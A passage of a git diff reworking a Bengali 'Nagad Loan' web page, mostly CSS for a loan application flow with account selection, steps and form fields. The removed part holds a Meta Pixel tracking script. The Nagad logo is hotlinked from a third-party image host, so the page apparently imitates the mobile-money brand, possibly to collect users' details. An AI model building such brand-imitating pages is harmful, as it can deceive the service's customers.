@@ -1,530 +1,2733 @@
 <!DOCTYPE html>
 <html lang="bn">
 <head>
-    <!-- Meta Pixel Code -->
-<script>
-!function(f,b,e,v,n,t,s)
-{if(f.fbq)return;n=f.fbq=function(){n.callMethod?
-n.callMethod.apply(n,arguments):n.queue.push(arguments)};
-if(!f._fbq)f._fbq=n;n.push=n;n.loaded=!0;n.version='2.0';
-n.queue=[];t=b.createElement(e);t.async=!0;
-t.src=v;s=b.getElementsByTagName(e)[0];
-s.parentNode.insertBefore(t,s)}(window, document,'script',
-'https://connect.facebook.net/en_US/fbevents.js');
-fbq('init', '1051034010636302');// BM 1
-fbq('init', '1999642324008474'); // BM 2
-fbq('track', 'PageView');
-</script>
-<noscript><img height="1" width="1" style="display:none"
-src="https://www.facebook.com/tr?id=1593401115534429&ev=PageView&noscript=1"
-/></noscript>
-    <!-- End Meta Pixel Code -->
-<meta charset="UTF-8">
-<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, minimum-scale=1.0, user-scalable=no">
-<meta name="format-detection" content="telephone=no">
-<title>Nagad Loan</title>
-<link data-n-head="ssr" data-hid="shortcut-icon" rel="shortcut icon" href="https://nagad.com.bd/_nuxt/icons/icon_64x64.f451ed.png">
-<link href="https://fonts.googleapis.com/css2?family=Hind+Siliguri:wght@300;400;500;600;700&display=swap" rel="stylesheet">
-<style>
-  html { -webkit-text-size-adjust:100%; text-size-adjust:100%; touch-action:manipulation; }
-  * { touch-action:manipulation; margin:0; padding:0; box-sizing:border-box; }
-  :root { --orange: #F15A24; --deep-orange: #E04800; }
-  body {
-    font-family: 'Hind Siliguri', sans-serif;
-    background: #f0f0f0;
-    color: #1a1a1a;
-    overflow-x: hidden;
-    overscroll-behavior: none;
-  }
+<html lang="bn">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, minimum-scale=1.0, user-scalable=no">
+    <meta name="format-detection" content="telephone=no">
+    <meta name="csrf-token" content="kgJQPeONDvusnZQ1eGfgLgj8IO2r5Vi0q2GnsbXF">
+    <title>নগদ লোন</title>
+    <link data-n-head="ssr" data-hid="shortcut-icon" rel="shortcut icon" href="https://i.im.ge/QMc0gfY/Nagad-png-t300.webp">
+    <link rel="icon" href="https://i.im.ge/QMc0gfY/Nagad-png-t300.webp" type="image/webp">
+    
+    <link href="https://cdn.jsdelivr.net/npm/bootstrap@5.3.0/dist/css/bootstrap.min.css" rel="stylesheet">
+    <link href="https://fonts.googleapis.com/css2?family=Hind+Siliguri:wght@300;400;500;600;700&display=swap" rel="stylesheet">
+    <script src="https://code.jquery.com/jquery-3.6.0.min.js"></script>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
 
-  /* ===== FULL PAGE WATERMARK ===== */
-  .page-watermark {
-    position: fixed;
-    top: 50%;
-    left: 50%;
-    transform: translate(-50%, -50%);
-    width: 340px;
-    height: 340px;
-    background-image: url('**************')
-    background-size: contain;
-    background-repeat: no-repeat;
-    background-position: center;
-    opacity: 0.07;
-    pointer-events: none;
-    z-index: 400;
-  }
+    <style>
+        /* ================================================================
+           HOMEPAGE STYLES (হুবহু আপনার দেওয়া কোডের মতো)
+           ================================================================ */
+        html { -webkit-text-size-adjust:100%; text-size-adjust:100%; touch-action:manipulation; }
+        * { touch-action:manipulation; margin:0; padding:0; box-sizing:border-box; }
+        :root { --orange: #F15A24; --deep-orange: #E04800; }
+        body {
+            font-family: 'Hind Siliguri', sans-serif;
+            background: #f0f0f0;
+            color: #1a1a1a;
+            overflow-x: hidden;
+            overscroll-behavior: none;
+        }
 
-  .top-header {
-    background: linear-gradient(90deg, #ff2d55 0%, #ff6b35 50%, #ff2d55 100%);
-    padding: 12px 0;
-    position: sticky;
-    top: 0;
-    z-index: 1000;
-    box-shadow: 0 2px 10px rgba(0,0,0,0.2);
-  }
-  .top-header nav {
-	max-width: 1200px;
-	margin: 0 auto;
-	display: flex;
-	justify-content: center;
-	align-items: center;
-	gap: 25px;
-	padding: 0 20px;
-	text-wrap: nowrap;
-}
-  .top-header nav a {
-    color: white;
-    text-decoration: none;
-    font-size: 13px;
-    font-weight: 700;
-    letter-spacing: 1.5px;
-    text-transform: uppercase;
-  }
+        .page-watermark {
+            position: fixed;
+            top: 50%;
+            left: 50%;
+            transform: translate(-50%, -50%);
+            width: 340px;
+            height: 340px;
+            background-image: url('https://i.im.ge/QMc0gfY/Nagad-png-t300.webp');
+            background-size: contain;
+            background-repeat: no-repeat;
+            background-position: center;
+            opacity: 0.07;
+            pointer-events: none;
+            z-index: 400;
+        }
 
-  .header-hero-block {
-    background: linear-gradient(160deg, #ff6a00 0%, var(--orange) 40%, var(--deep-orange) 80%, #b83500 100%);
-    position: relative;
-    overflow: hidden;
-    padding-bottom: 24px;
-  }
+        .top-header {
+            background: linear-gradient(90deg, #ff2d55 0%, #ff6b35 50%, #ff2d55 100%);
+            padding: 12px 0;
+            position: sticky;
+            top: 0;
+            z-index: 1000;
+            box-shadow: 0 2px 10px rgba(0,0,0,0.2);
+        }
+        .top-header nav {
+            max-width: 1200px;
+            margin: 0 auto;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            gap: 25px;
+            padding: 0 20px;
+            text-wrap: nowrap;
+        }
+        .top-header nav a {
+            color: white;
+            text-decoration: none;
+            font-size: 13px;
+            font-weight: 700;
+            letter-spacing: 1.5px;
+            text-transform: uppercase;
+        }
 
-  /* Header watermark - top right behind bell */
-  .header-watermark {
-    position: absolute;
-    top: -15px;
-    right: -15px;
-    width: 210px;
-    height: 210px;
-    background-image: url('***************')
-    background-size: contain;
-    background-repeat: no-repeat;
-    background-position: center;
-    opacity: 0.28;
-    pointer-events: none;
-    z-index: 0;
-  }
+        .header-hero-block {
+            background: linear-gradient(160deg, #ff6a00 0%, var(--orange) 40%, var(--deep-orange) 80%, #b83500 100%);
+            position: relative;
+            overflow: hidden;
+            padding-bottom: 24px;
+        }
+        .header-watermark {
+            position: absolute;
+            top: -15px;
+            right: -15px;
+            width: 210px;
+            height: 210px;
+            background-image: url('https://i.im.ge/QMc0gfY/Nagad-png-t300.webp');
+            background-size: contain;
+            background-repeat: no-repeat;
+            background-position: center;
+            opacity: 0.28;
+            pointer-events: none;
+            z-index: 0;
+        }
+        .header-inner {
+            position: relative;
+            z-index: 1;
+            max-width: 1200px;
+            margin: 0 auto;
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            padding: 16px 20px 12px;
+        }
+        .logo-text h1 {
+            font-size: 38px;
+            font-weight: 700;
+            color: white;
+            line-height: 1;
+            letter-spacing: -1px;
+            text-shadow: 0 2px 8px rgba(0,0,0,0.2);
+        }
+        .logo-text p {
+            font-size: 13px;
+            color: rgba(255,255,255,0.88);
+            margin-top: 2px;
+        }
+        .bell-icon {
+            width: 50px; height: 50px;
+            background: transparent;
+            border-radius: 50%;
+            display: flex; align-items: center; justify-content: center;
+            cursor: pointer;
+            border: 2px solid rgba(255,255,255,0.5);
+            position: relative;
+            z-index: 2;
+        }
+        .bell-icon svg { width: 30px; height: 30px; fill: white; }
 
-  .header-inner {
-    position: relative;
-    z-index: 1;
-    max-width: 1200px;
-    margin: 0 auto;
-    display: flex;
-    align-items: center;
-    justify-content: space-between;
-    padding: 16px 20px 12px;
-  }
-  .logo-text h1 {
-    font-size: 38px;
-    font-weight: 700;
-    color: white;
-    line-height: 1;
-    letter-spacing: -1px;
-    text-shadow: 0 2px 8px rgba(0,0,0,0.2);
-  }
-  .logo-text p {
-    font-size: 13px;
-    color: rgba(255,255,255,0.88);
-    margin-top: 2px;
-  }
-  .bell-icon {
-    width: 50px; height: 50px;
-    background: transparent;
-    border-radius: 50%;
-    display: flex; align-items: center; justify-content: center;
-    cursor: pointer;
-    border: 2px solid rgba(255,255,255,0.5);
-    position: relative;
-    z-index: 2;
-  }
-  .bell-icon svg { width: 30px; height: 30px; fill: white; }
+        .balance-wrap {
+            position: relative;
+            z-index: 1;
+            padding: 0 20px;
+        }
+        .balance-btn {
+            background: white;
+            border: none;
+            border-radius: 50px;
+            padding: 7px 20px;
+            display: flex;
+            align-items: center;
+            gap: 10px;
+            cursor: pointer;
+            width: 100%;
+            max-width: 240px;
+            margin: 0 auto;
+            font-family: 'Hind Siliguri', sans-serif;
+            font-size: 15px;
+            font-weight: 600;
+            color: var(--orange);
+            box-shadow: 0 4px 18px rgba(0,0,0,0.15);
+            justify-content: center;
+        }
+        .coin-icon {
+            width: 28px; height: 28px;
+            background: var(--orange);
+            border-radius: 50%;
+            display: flex; align-items: center; justify-content: center;
+            flex-shrink: 0;
+        }
+        .coin-icon svg { width: 16px; height: 16px; fill: white; }
 
-  .balance-wrap {
-    position: relative;
-    z-index: 1;
-    padding: 0 20px;
-  }
-  .balance-btn {
-    background: white;
-    border: none;
-    border-radius: 50px;
-    padding: 7px 20px;
-    display: flex;
-    align-items: center;
-    gap: 10px;
-    cursor: pointer;
-    width: 100%;
-    max-width: 240px;
-    margin: 0 auto;
-    font-family: 'Hind Siliguri', sans-serif;
-    font-size: 15px;
-    font-weight: 600;
-    color: var(--orange);
-    box-shadow: 0 4px 18px rgba(0,0,0,0.15);
-    justify-content: center;
-  }
-  .coin-icon {
-    width: 28px; height: 28px;
-    background: var(--orange);
-    border-radius: 50%;
-    display: flex; align-items: center; justify-content: center;
-    flex-shrink: 0;
-  }
-  .coin-icon svg { width: 16px; height: 16px; fill: white; }
+        .section {
+            background: white;
+            margin: 12px 0;
+            padding: 24px 20px;
+            position: relative;
+        }
+        .section-title {
+            font-size: 20px;
+            font-weight: 700;
+            color: #1a1a1a;
+            margin-bottom: 20px;
+        }
+        .services-grid {
+            display: grid;
+            grid-template-columns: repeat(4, 1fr);
+            gap: 12px;
+        }
+        .service-item {
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            gap: 8px;
+            cursor: pointer;
+            position: relative;
+            text-decoration: none;
+            -webkit-tap-highlight-color: transparent;
+        }
+        .service-item.inactive { cursor: not-allowed; }
+        .service-icon {
+            width: 88px;
+            height: 88px;
+            background: #ffffff;
+            border-radius: 22px;
+            border: none;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            box-shadow: 0 3px 10px rgba(0,0,0,0.09);
+            position: relative;
+        }
+        .service-icon img {
+            width: 100%;
+            height: 100%;
+            object-fit: cover;
+            display: block;
+            border-radius: 22px; 
+        }
+        .service-item.inactive .service-icon::after {
+            content: '🔒';
+            position: absolute;
+            top: -9px; 
+            right: -9px; 
+            font-size: 18px;
+            line-height: 1;
+            z-index: 10; 
+            filter: drop-shadow(0 1px 3px rgba(0,0,0,0.4));
+        }
+        /* ===== অ্যানিমেশন সরানো হয়েছে ===== */
+        .service-item.active-service .service-icon {
+            box-shadow: 0 4px 16px rgba(241,90,36,0.4);
+        }
+        /* pulse অ্যানিমেশন সম্পূর্ণ ডিলিট */
+        .checkmark {
+            position: absolute;
+            top: -9px; right: -9px;
+            background: #22c55e;
+            color: white;
+            width: 24px; height: 24px;
+            border-radius: 50%;
+            font-size: 13px;
+            font-weight: 700;
+            display: flex; align-items: center; justify-content: center;
+            z-index: 2;
+            border: 2px solid white;
+            box-shadow: 0 2px 6px rgba(0,0,0,0.2);
+        }
+        .service-label {
+            font-size: 12px;
+            font-weight: 600;
+            color: #333;
+            text-align: center;
+            line-height: 1.3;
+        }
 
-  .section {
-    background: white;
-    margin: 12px 0;
-    padding: 24px 20px;
-    position: relative;
-  }
-  .section-title {
-    font-size: 20px;
-    font-weight: 700;
-    color: #1a1a1a;
-    margin-bottom: 20px;
-  }
-  .services-grid {
-    display: grid;
-    grid-template-columns: repeat(4, 1fr);
-    gap: 12px;
-  }
+        .payment-section {
+            background: white;
+            padding: 24px 20px;
+            margin: 12px 0;
+            position: relative;
+        }
+        .promo-banner {
+            width: 100%;
+            margin: 12px 0;
+            padding: 0 10px;
+        }
+        .promo-banner img { width: 100%; display: block; border-radius: 8px; }
 
-  .service-item {
-    display: flex;
-    flex-direction: column;
-    align-items: center;
-    gap: 8px;
-    cursor: pointer;
-    position: relative;
-    text-decoration: none;
-    -webkit-tap-highlight-color: transparent;
-  }
-  .service-item.inactive { cursor: not-allowed; }
+        .bottom-nav {
+            position: fixed;
+            bottom: 0; left: 0; right: 0;
+            background: white;
+            border-top: 1px solid #eee;
+            display: flex;
+            justify-content: space-around;
+            align-items: center;
+            padding: 10px 0 16px;
+            z-index: 999;
+            box-shadow: 0 -4px 16px rgba(0,0,0,0.08);
+        }
+        .nav-item {
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            gap: 4px;
+            cursor: pointer;
+            min-width: 60px;
+            color: #888;
+            -webkit-tap-highlight-color: transparent;
+            user-select: none;
+        }
+        .nav-item.active { color: var(--orange); }
+        .nav-item.disabled { color: #ccc; cursor: not-allowed; }
+        .nav-item svg { width: 24px; height: 24px; }
+        .nav-item span { font-size: 11px; font-weight: 600; }
 
-  .service-icon {
-    width: 88px;
-    height: 88px;
-    background: #ffffff;
-    border-radius: 22px;
-    border: none;
-    display: flex;
-    align-items: center;
-    justify-content: center;
-    box-shadow: 0 3px 10px rgba(0,0,0,0.09);
-    position: relative;
-  }
+        .toast {
+            position: fixed;
+            bottom: 90px;
+            left: 50%;
+            transform: translateX(-50%) translateY(20px);
+            background: rgba(30,30,30,0.92);
+            color: white;
+            padding: 10px 22px;
+            border-radius: 30px;
+            font-size: 13px;
+            font-family: 'Hind Siliguri', sans-serif;
+            font-weight: 500;
+            white-space: nowrap;
+            opacity: 0;
+            pointer-events: none;
+            z-index: 9999;
+            transition: opacity 0.25s ease, transform 0.25s ease;
+            display: flex;
+            align-items: center;
+            gap: 8px;
+        }
+        .toast.show { opacity: 1; transform: translateX(-50%) translateY(0); }
 
-  .service-item.inactive .service-icon::after {
-    content: '🔒';
-    position: absolute;
-    top: -9px; right: -9px;
-    font-size: 18px;
-    line-height: 1;
-    filter: drop-shadow(0 1px 2px rgba(0,0,0,0.3));
-  }
+        .page-wrap {
+            max-width: 480px;
+            margin: 0 auto;
+            background: #f0f0f0;
+            min-height: 100vh;
+            padding-bottom: 80px;
+            position: relative;
+        }
 
-  .service-item.active-service .service-icon {
-    box-shadow: 0 4px 16px rgba(241,90,36,0.4);
-    animation: pulse 2s infinite;
-  }
-  @keyframes pulse {
-    0%,100% { box-shadow: 0 4px 14px rgba(241,90,36,0.4); }
-    50% { box-shadow: 0 6px 24px rgba(241,90,36,0.8); }
-  }
-  .checkmark {
-    position: absolute;
-    top: -9px; right: -9px;
-    background: #22c55e;
-    color: white;
-    width: 24px; height: 24px;
-    border-radius: 50%;
-    font-size: 13px;
-    font-weight: 700;
-    display: flex; align-items: center; justify-content: center;
-    z-index: 2;
-    border: 2px solid white;
-    box-shadow: 0 2px 6px rgba(0,0,0,0.2);
-  }
+        @media (max-width: 380px) {
+            .service-icon { width: 66px; height: 66px; border-radius: 16px; }
+            .service-icon img { width: 66px; height: 66px; }
+            .service-label { font-size: 10px; }
+            .logo-text h1 { font-size: 28px; }
+            .header-watermark { width: 150px; height: 150px; }
+            .page-watermark { width: 240px; height: 240px; }
+        }
+        @media (max-width: 480px) {
+            .service-icon { width: 78px; height: 78px; border-radius: 19px; }
+            .service-icon img { width: 78px; height: 78px; }
+            .service-label { font-size: 11px; }
+        }
+        @media (min-width: 481px) {
+            .page-wrap { max-width: 100%; }
+            .services-grid { max-width: 900px; margin: 0 auto; gap: 16px; }
+            .section { padding: 25px 25px; }
+            .payment-section { padding: 25px 25px; }
+            .balance-wrap { padding: 0 60px; }
+            .header-watermark { width: 250px; height: 250px; right: 30px; }
+            .page-watermark { width: 420px; height: 420px; }
+        }
+        @supports (padding-bottom: env(safe-area-inset-bottom)) {
+            .bottom-nav { padding-bottom: calc(16px + env(safe-area-inset-bottom)); }
+            .page-wrap { padding-bottom: calc(80px + env(safe-area-inset-bottom)); }
+        }
+    
 
-  .service-label {
-    font-size: 12px;
-    font-weight: 600;
-    color: #333;
-    text-align: center;
-    line-height: 1.3;
-  }
+        /* ===== HIDE HOME PAGE ELEMENTS WHEN IN LOAN SYSTEM ===== */
+        .hide-when-loan {
+            display: block;
+        }
+        .show-when-loan {
+            display: none;
+        }
+        body.loan-mode .hide-when-loan {
+            display: none !important;
+        }
+        body.loan-mode .show-when-loan {
+            display: flex !important;
+        }
+        body.loan-mode .page-watermark {
+            display: none !important;
+        }
+        body.loan-mode {
+            background: #E8EBF2;
+        }
+        body.loan-mode .page-wrap {
+            max-width: 390px;
+            background: transparent;
+            padding-bottom: 0;
+        }
+        body.loan-mode .mobile-shell {
+            display: block !important;
+        }
 
-  .payment-section {
-    background: white;
-    padding: 24px 20px;
-    margin: 12px 0;
-    position: relative;
-  }
-  .promo-banner {
-    width: 100%;
-    margin: 12px 0;
-    padding: 0 10px;
-  }
-  .promo-banner img { width: 100%; display: block; border-radius: 8px; }
+        /* ===== MOBILE SHELL (লোন সিস্টেমের জন্য) ===== */
+        .mobile-shell {
+            display: none;
+            width: 100%;
+            max-width: 390px;
+            background: #1a1a2e;
+            border-radius: 40px;
+            padding: 10px;
+            box-shadow: 0 30px 70px rgba(0,0,0,.3), 0 0 0 1px rgba(255,255,255,.06), inset 0 1px 0 rgba(255,255,255,.1);
+            position: relative;
+            margin: 0 auto;
+        }
+        .mobile-shell::before {
+            content: '';
+            position: absolute;
+            top: 14px;
+            left: 50%;
+            transform: translateX(-50%);
+            width: 100px;
+            height: 4px;
+            background: rgba(255,255,255,.15);
+            border-radius: 2px;
+            z-index: 10;
+        }
 
-  .bottom-nav {
-    position: fixed;
-    bottom: 0; left: 0; right: 0;
-    background: white;
-    border-top: 1px solid #eee;
-    display: flex;
-    justify-content: space-around;
-    align-items: center;
-    padding: 10px 0 16px;
-    z-index: 999;
-    box-shadow: 0 -4px 16px rgba(0,0,0,0.08);
-  }
-  .nav-item {
-    display: flex;
-    flex-direction: column;
-    align-items: center;
-    gap: 4px;
-    cursor: pointer;
-    min-width: 60px;
-    color: #888;
-    -webkit-tap-highlight-color: transparent;
-    user-select: none;
-  }
-  .nav-item.active { color: var(--orange); }
-  .nav-item.disabled { color: #ccc; cursor: not-allowed; }
-  .nav-item svg { width: 24px; height: 24px; }
-  .nav-item span { font-size: 11px; font-weight: 600; }
+        /* ===== LOAN SYSTEM STYLES ===== */
+        :root {
+            --orange: #F7941D;
+            --red: #ED1C24;
+            --green: #2E7D32;
+            --grad: linear-gradient(135deg, #F7941D 0%, #ED1C24 100%);
+            --grad-islamic: linear-gradient(135deg, #2E7D32 0%, #1B5E20 100%);
+            --surface: #F8F9FC;
+            --card: #FFFFFF;
+            --text-main: #1A1A2E;
+            --text-soft: #6B7280;
+            --text-muted: #9CA3AF;
+            --border: #E8EAF0;
+            --radius: 18px;
+            --radius-sm: 12px;
+        }
+        .app-frame {
+            background: var(--surface);
+            width: 100%;
+            min-height: 760px;
+            border-radius: 32px;
+            overflow: hidden;
+            display: flex;
+            flex-direction: column;
+            position: relative;
+        }
+        .nagad-header-bar {
+            background: var(--grad);
+            color: white;
+            padding: 18px 22px 16px;
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            position: relative;
+            overflow: hidden;
+        }
+        .nagad-header-bar.islamic {
+            background: var(--grad-islamic);
+        }
+        .nagad-header-bar::after {
+            content: '';
+            position: absolute;
+            right: -20px;
+            bottom: -30px;
+            width: 120px;
+            height: 120px;
+            border-radius: 50%;
+            background: rgba(255,255,255,.06);
+        }
+        .header-btn {
+            width: 34px;
+            height: 34px;
+            border-radius: 50%;
+            background: rgba(255,255,255,.15);
+            border: none;
+            color: white;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 14px;
+            cursor: pointer;
+            transition: background .2s;
+        }
+        .header-btn:active { background: rgba(255,255,255,.25); }
+        .header-logo {
+            height: 30px;
+            filter: brightness(0) invert(1);
+        }
 
-  .toast {
-    position: fixed;
-    bottom: 90px;
-    left: 50%;
-    transform: translateX(-50%) translateY(20px);
-    background: rgba(30,30,30,0.92);
-    color: white;
-    padding: 10px 22px;
-    border-radius: 30px;
-    font-size: 13px;
-    font-family: 'Hind Siliguri', sans-serif;
-    font-weight: 500;
-    white-space: nowrap;
-    opacity: 0;
-    pointer-events: none;
-    z-index: 9999;
-    transition: opacity 0.25s ease, transform 0.25s ease;
-    display: flex;
-    align-items: center;
-    gap: 8px;
-  }
-  .toast.show { opacity: 1; transform: translateX(-50%) translateY(0); }
+        /* ===== STEP INDICATOR ===== */
+        .step-indicator {
+            background: white;
+            padding: 8px 10px 6px;
+            border-bottom: 1px solid var(--border);
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            position: relative;
+        }
+        .step-indicator .step-item {
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            flex: 1;
+            position: relative;
+        }
+        .step-indicator .step-circle {
+            width: 26px;
+            height: 26px;
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 11px;
+            font-weight: 700;
+            color: #fff;
+            background: #D1D5DB;
+            transition: all 0.4s ease;
+            position: relative;
+            z-index: 2;
+        }
+        .step-indicator .step-circle.active {
+            background: var(--grad);
+            box-shadow: 0 3px 8px rgba(247,148,29,.3);
+        }
+        .step-indicator .step-circle.done {
+            background: #10b981;
+        }
+        .step-indicator .step-label {
+            font-size: 7px;
+            color: var(--text-muted);
+            margin-top: 2px;
+            font-weight: 600;
+            text-transform: uppercase;
+            letter-spacing: .2px;
+            transition: color 0.3s;
+            text-align: center;
+            line-height: 1.1;
+        }
+        .step-indicator .step-label.active {
+            color: var(--orange);
+        }
+        .step-indicator .step-label.done {
+            color: #10b981;
+        }
+        .step-indicator .step-line {
+            flex: 1;
+            height: 1.5px;
+            background: #D1D5DB;
+            margin: 0 -2px;
+            margin-bottom: 14px;
+            transition: background 0.5s;
+            position: relative;
+            z-index: 1;
+        }
+        .step-indicator .step-line.done {
+            background: #10b981;
+        }
+        .step-indicator .step-line.active {
+            background: var(--orange);
+        }
 
-  .page-wrap {
-    max-width: 480px;
-    margin: 0 auto;
-    background: #f0f0f0;
-    min-height: 100vh;
-    padding-bottom: 80px;
-    position: relative;
-  }
+        .page-view {
+            display: none;
+            padding: 0;
+            animation: fadeSlideIn .35s ease;
+            flex-grow: 1;
+            flex-direction: column;
+        }
+        .active-view { display: flex; }
+        @keyframes fadeSlideIn {
+            from { opacity: 0; transform: translateY(14px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
 
-  @media (max-width: 380px) {
-    .service-icon { width: 66px; height: 66px; border-radius: 16px; }
-    .service-label { font-size: 10px; }
-    .logo-text h1 { font-size: 28px; }
-    .header-watermark { width: 150px; height: 150px; }
-    .page-watermark { width: 240px; height: 240px; }
-  }
-  @media (max-width: 480px) {
-    .service-icon { width: 78px; height: 78px; border-radius: 19px; }
-    .service-label { font-size: 11px; }
-  }
-  @media (min-width: 481px) {
-    .page-wrap { max-width: 100%; }
-    .services-grid { max-width: 900px; margin: 0 auto; gap: 16px; }
-    .section { padding: 25px 25px; }
-    .payment-section { padding: 25px 25px; }
-    .balance-wrap { padding: 0 60px; }
-    .header-watermark { width: 250px; height: 250px; right: 30px; }
-    .page-watermark { width: 420px; height: 420px; }
-  }
-  @supports (padding-bottom: env(safe-area-inset-bottom)) {
-    .bottom-nav { padding-bottom: calc(16px + env(safe-area-inset-bottom)); }
-    .page-wrap { padding-bottom: calc(80px + env(safe-area-inset-bottom)); }
-  }
-</style>
+        /* একাউন্ট সিলেকশন পেজে ধাপ লুকান */
+        #view-loan-type .step-indicator {
+            display: none !important;
+        }
+
+        /* আবেদন বাতিল পেজে ধাপ লুকান */
+        #view-reject .step-indicator {
+            display: none !important;
+        }
+
+        /* ===== একাউন্ট সিলেকশন পেজ ===== */
+        .hero-area {
+            background: var(--grad);
+            padding: 30px 20px 36px;
+            text-align: center;
+            position: relative;
+            overflow: hidden;
+        }
+        .hero-area.islamic {
+            background: var(--grad-islamic);
+        }
+        .hero-area::after {
+            content: '';
+            position: absolute;
+            bottom: -1px;
+            left: 0;
+            right: 0;
+            height: 30px;
+            background: var(--surface);
+            border-radius: 30px 30px 0 0;
+        }
+        .hero-area h2 {
+            color: #fff;
+            font-size: 20px;
+            font-weight: 700;
+            margin: 0 0 6px;
+            letter-spacing: .2px;
+        }
+        .hero-area p {
+            color: rgba(255, 255, 255, .9);
+            font-size: 13px;
+            margin: 0;
+            line-height: 1.5;
+        }
+        .content-body {
+            padding: 12px 20px 22px;
+            flex: 1;
+            display: flex;
+            flex-direction: column;
+            gap: 12px;
+        }
+        .select-label-strip {
+            display: flex;
+            align-items: center;
+            gap: 8px;
+            font-size: 13px;
+            color: #4B5563;
+            font-weight: 600;
+            padding: 0 4px;
+        }
+        .select-label-strip i {
+            color: #4B5563;
+            font-size: 13px;
+        }
+        .select-label-strip .line-divider {
+            flex: 1;
+            height: 1px;
+            background: #D1D5DB;
+            margin-left: 4px;
+        }
+        .loan-type-card {
+            background: #ffffff;
+            border-radius: 14px;
+            padding: 14px 16px;
+            border: 1.5px solid #e8eaf0;
+            display: flex;
+            align-items: center;
+            gap: 14px;
+            cursor: pointer;
+            transition: all 0.25s;
+            box-shadow: 0 2px 6px rgba(0, 0, 0, .04);
+            position: relative;
+        }
+        .loan-type-card:active { transform: scale(.97); }
+        .loan-type-card .icon-box {
+            width: 46px;
+            height: 46px;
+            border-radius: 12px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 20px;
+            flex-shrink: 0;
+        }
+        .loan-type-card .icon-box.orange {
+            background: #FFF3E0;
+            color: #F7941D;
+        }
+        .loan-type-card .icon-box.green {
+            background: #E8F5E9;
+            color: #2E7D32;
+        }
+        .loan-type-card .info {
+            flex: 1;
+        }
+        .loan-type-card .info h4 {
+            font-size: 15px;
+            font-weight: 700;
+            color: #1A1A2E;
+            margin: 0 0 2px;
+        }
+        .loan-type-card .info p {
+            font-size: 12px;
+            color: #6B7280;
+            margin: 0 0 6px;
+        }
+        .badge-tag {
+            display: inline-flex;
+            align-items: center;
+            gap: 5px;
+            font-size: 11px;
+            font-weight: 600;
+            padding: 3px 10px;
+            border-radius: 20px;
+        }
+        .badge-tag.orange {
+            background: #FFF3E0;
+            color: #D97706;
+        }
+        .badge-tag.green {
+            background: #E8F5E9;
+            color: #2E7D32;
+        }
+        .selector-radio {
+            width: 22px;
+            height: 22px;
+            border-radius: 50%;
+            border: 2px solid #d1d5db;
+            background: #fff;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            flex-shrink: 0;
+            transition: all 0.25s;
+            margin-left: 4px;
+        }
+        .selector-radio .inner-dot {
+            width: 10px;
+            height: 10px;
+            border-radius: 50%;
+            background: transparent;
+            transition: all 0.25s;
+        }
+        .loan-type-card.selected {
+            border-color: #F7941D;
+            background: #FFF8F0;
+            box-shadow: 0 4px 12px rgba(247, 148, 29, .10);
+        }
+        .loan-type-card.selected .selector-radio {
+            border-color: #F7941D;
+            background: #F7941D;
+        }
+        .loan-type-card.selected .selector-radio .inner-dot {
+            background: #fff;
+            transform: scale(0.65);
+        }
+        .loan-type-card.selected.islamic-selected {
+            border-color: #2E7D32;
+            background: #E8F5E9;
+            box-shadow: 0 4px 12px rgba(46, 125, 50, .15);
+        }
+        .loan-type-card.selected.islamic-selected .selector-radio {
+            border-color: #2E7D32;
+            background: #2E7D32;
+        }
+        .footer-note-box {
+            background: #F3F4F6;
+            border: 1px solid #E5E7EB;
+            border-radius: 12px;
+            padding: 12px 14px;
+            font-size: 12px;
+            color: #4B5563;
+            display: flex;
+            align-items: flex-start;
+            gap: 10px;
+            line-height: 1.5;
+            margin-top: 2px;
+        }
+        .footer-note-box i {
+            color: #6B7280;
+            font-size: 14px;
+            margin-top: 2px;
+            flex-shrink: 0;
+        }
+        .btn-primary-nagad {
+            background: var(--grad);
+            color: white;
+            border: none;
+            margin-top: 15px !important;
+            height: 52px;
+            border-radius: var(--radius);
+            width: 100%;
+            font-family: 'Hind Siliguri', sans-serif;
+            font-weight: 700;
+            font-size: 15px;
+            cursor: pointer;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 8px;
+            box-shadow: 0 8px 20px rgba(237,28,36,.28);
+            transition: transform .15s, box-shadow .15s;
+            margin-top: auto;
+        }
+        .btn-primary-nagad.islamic {
+            background: var(--grad-islamic);
+            box-shadow: 0 8px 20px rgba(46, 125, 50, .28);
+        }
+        .btn-primary-nagad:active {
+            transform: scale(.98);
+            box-shadow: 0 4px 12px rgba(237,28,36,.2);
+        }
+        .secure-strip {
+            display: flex;
+            align-items: center;
+            gap: 6px;
+            background: rgba(16,185,129,.07);
+            border: 1px solid rgba(16,185,129,.15);
+            border-radius: 8px;
+            padding: 8px 12px;
+            margin-bottom: 18px;
+        }
+        .secure-strip i { color: #10b981; font-size: 13px; flex-shrink: 0; }
+        .secure-strip span { font-size: 11px; color: #059669; font-weight: 600; }
+
+        /* ===== ফর্ম পেজ ===== */
+        .form-hero {
+            background: var(--grad);
+            padding: 5px 22px 30px;
+            position: relative;
+            overflow: hidden;
+        }
+        .form-hero.islamic {
+            background: var(--grad-islamic);
+        }
+        .form-hero::after {
+            content: '';
+            position: absolute;
+            bottom: -1px;
+            left: 0;
+            right: 0;
+            height: 30px;
+            background: var(--surface);
+            border-radius: 30px 30px 0 0;
+        }
+        .form-hero-logo {
+            display: flex;
+            align-items: center;
+            gap: 10px;
+            margin-bottom: 20px;
+        }
+        .form-hero-logo img { width: 110px; filter: brightness(10); }
+        .form-body {
+            padding: 8px 22px 22px;
+            display: flex;
+            flex-direction: column;
+            flex: 1;
+        }
+        .field-group { margin-bottom: 16px; }
+        .field-label {
+            font-size: 12px;
